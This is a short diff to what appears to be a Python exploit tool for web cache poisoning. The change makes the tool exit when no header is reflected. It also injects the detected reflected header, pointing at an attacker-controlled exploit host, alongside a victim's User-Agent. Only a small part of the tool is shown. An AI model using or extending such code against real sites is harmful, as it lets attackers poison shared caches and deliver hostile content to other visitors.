@@ -165,6 +165,11 @@ def main(
             live.refresh()
 
 
+    if not reflected_header:
+        console.print("[bold red][-] No reflected header found.[/bold red]")
+        raise typer.Exit(code=1)
+
+
     console.print(
         f"[bold green][+][/bold green] Header [bold yellow]{escape(reflected_header)}[/bold yellow] "
         f"reflected on endpoint [bold cyan]{escape(endpoint)}[/bold cyan]"
@@ -220,7 +225,7 @@ def main(
 
     malicious_header = {
         "User-Agent": victim_ua,
-        "X-Host": exploit.removeprefix("https://").rstrip("/")
+        reflected_header: exploit.removeprefix("https://").rstrip("/")
     }
     
     table = Table(
